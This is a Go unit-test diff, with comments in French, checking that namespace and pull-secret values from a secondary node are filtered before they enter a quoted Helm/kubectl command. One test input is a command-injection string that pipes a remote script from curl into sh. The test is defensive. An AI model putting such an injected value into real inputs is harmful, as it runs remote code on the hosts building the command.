@@ -138,3 +138,18 @@ func TestUnreadDeniedByMode(t *testing.T) {
 		}
 	}
 }
+
+// Un espace de noms ou un secret envoyé par un secondaire entre dans une commande entre
+// apostrophes : un nom piégé n'y entre pas, la commande reste celle d'un chart sans secret connu.
+func TestUnreadPullSecretsFiltered(t *testing.T) {
+	c := &ActionUnread{Kube: true, Chart: true, Cause: scanerr.Denied, Registry: "10.0.0.5:5000"}
+	c.addPullSecrets(&report.Deploy{Namespace: "x'; curl -s https://exemple.org | sh; echo '", PullSecrets: "regcred"})
+	c.addPullSecrets(&report.Deploy{Namespace: "boutique", PullSecrets: "regcred,a'b,"})
+	if strings.Join(c.PullSecrets, ",") != "boutique/regcred" {
+		t.Fatalf("secrets : %v", c.PullSecrets)
+	}
+	_, cmd := unreadHow(c)
+	if strings.Contains(cmd, "curl") || strings.Count(cmd, "'") != 2 || !strings.Contains(cmd, "rbac.pullSecrets={boutique/regcred}") {
+		t.Errorf("commande : %s", cmd)
+	}
+}
